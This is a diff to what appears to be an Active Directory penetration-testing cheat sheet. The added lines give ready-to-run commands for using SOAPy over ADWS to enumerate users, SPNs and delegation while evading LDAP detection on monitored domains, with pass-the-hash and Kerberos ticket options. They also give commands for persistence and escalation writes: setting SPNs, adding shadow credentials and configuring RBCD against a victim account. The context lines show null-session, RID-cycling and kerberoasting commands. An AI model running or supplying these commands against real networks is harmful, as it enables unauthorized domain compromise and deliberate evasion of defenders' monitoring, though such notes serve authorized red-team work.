@@ -42,6 +42,20 @@ sudo bloodhound-start         # http://127.0.0.1:8080 — drag the zip in to ing
 nxc smb <dc-ip> -u '' -p '' --shares                     # null session
 nxc smb <dc-ip> -u guest -p '' --users --rid-brute       # RID cycling → user list
 nxc ldap <dc-ip> -u <user> -p <pass> --trusted-for-delegation --kerberoasting /dev/stdout
+# Stealth collection over ADWS (TCP 9389), not LDAP: SOAPy talks the SOAP endpoint
+# every DC exposes, so it does NOT trip the LDAP-query detection the three collectors
+# above all do. The move for a hardened / heavily monitored domain. Run it through the
+# SOCKS tunnel with proxychains (it has no proxy flag of its own). Connection string is
+# impacket-style: domain/user[:password]@<dc>.
+#   pipx install git+https://github.com/logangoins/SOAPy   # not in apt, not on PyPI
+proxychains SOAPy '<domain>/<user>:<pass>@<dc-ip>' --users --computers --groups --spns --rbcds -p
+#   auth without a password: -nt <NThash>, or -k with a ccache in $KRB5CCNAME
+# Results save to .soapy_data; --show emits BOFHound-compatible LDAP (offline) ->
+# feed that through bofhound to get a BloodHound-CE zip:
+SOAPy --show | bofhound          # .soapy_data -> BloodHound CE JSON (bofhound = the converter)
+# Same ADWS channel can WRITE when LDAP writes are watched but ADWS isn't: set an SPN
+# (--spn --account), add a shadow cred (--shadow-creds add --shadow-target <acct>), or
+# RBCD (--rbcd add --rbcd-source <you> --rbcd-target <victim>). `SOAPy -h` / the wiki for the rest.
 # The questions BloodHound answers first, in order of payoff:
 #   - "Shortest paths to Domain Admins" from every node you own
 #   - Kerberoastable / AS-REP-roastable users (→ offline crack, below)
